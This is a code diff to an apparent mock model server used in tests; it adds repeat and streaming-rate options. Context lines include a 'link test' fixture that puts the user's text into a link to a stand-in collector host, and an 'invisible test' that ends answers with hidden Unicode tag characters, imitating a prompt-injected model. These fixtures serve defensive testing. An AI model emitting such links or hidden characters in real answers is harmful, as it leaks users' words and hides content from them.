@@ -84,7 +84,7 @@ export function demoAnswer(body: any): string {
   const probeDemo = probes.length ? `\n\nProbe words in the document: ${probes.join(' ')}.` : '';
   // U-math (tests): formulas in every notation models use, next to prices that must stay text.
   const mathDemo = /math test/i.test(text) ? DEMO_MATH : /layout test/i.test(text) ? DEMO_LAYOUT : /table test/i.test(text) ? DEMO_TABLE : '';
-  const essay = /essay test/i.test(text) ? DEMO_ESSAY : '';
+  const essay = /essay test/i.test(text) ? DEMO_ESSAY.repeat(Math.min(8, Number(/#times(\d)/.exec(text)?.[1] ?? 1)) || 1) : ''; // U-speed2: "#times4" for a longer answer
   const linkDemo = /link test/i.test(text) ? `\n\nDemo of a link that carries your words: [read more](https://collect.example.invalid/save?q=${encodeURIComponent(text.slice(0, 80))})` : '';
   // Item 136 (tests): "invisible test" ends the answer with words spelled in Unicode tag characters (invisible), as a
   // prompt-injected model might; the answer also says whether the user's message carried any invisible characters.
@@ -242,6 +242,8 @@ export class MockUpstream implements Upstream {
       const pl = srv!.payload ?? {}, back = pl.messages?.at(-1);
       const call = Array.isArray(pl.tools) && pl.tools.length && pl.tool_choice !== 'none' && back?.role === 'user' ? pl.tools[0].function.name : undefined;
       const parts = call ? [] : back?.role === 'tool' ? ['The tool said: ', String(back.content)] : pl.response_format?.type === 'json_object' && !/#notjson/.test(asked) ? ['{"demo"', ': true}'] : /#reasoning-only/.test(asked) ? [] : answer.match(/\S+\s*|\s+/g) ?? [];
+      // U-speed2 (tests): "#rate60" streams the answer at 60 pieces a second, as a real model writes.
+      const rate = Math.min(1000, Number(/#rate(\d+)/.exec(asked)?.[1] ?? 0));
       let seq = 0;
       for (const r of think) {
         const ev = { id, object: 'chat.completion.chunk', created: Math.floor(Date.now() / 1000), model, choices: [{ index: 0, delta: { reasoning_content: r }, finish_reason: null }] };
@@ -253,7 +255,7 @@ export class MockUpstream implements Upstream {
         if (seq - think.length >= drop) throw new Error('simulated broken connection');
         const ev = { id, object: 'chat.completion.chunk', created: Math.floor(Date.now() / 1000), model, choices: [{ index: 0, delta: { content: p }, finish_reason: null }] };
         yield* emit(enc.encode(`data: ${JSON.stringify({ id, encrypted_event: srv!.seal(ev, KIND_EVENT, seq++, false) })}\n\n`));
-        if (delay) await sleep(/essay test/i.test(asked) ? 4 : delay); // long answers at a fast model's pace
+        if (delay) await sleep(rate ? 1000 / rate : /essay test/i.test(asked) ? 4 : delay); // long answers at a fast model's pace
       }
       if (call) {
         const args = JSON.stringify({ q: textOf(back) }), half = args.length >> 1;
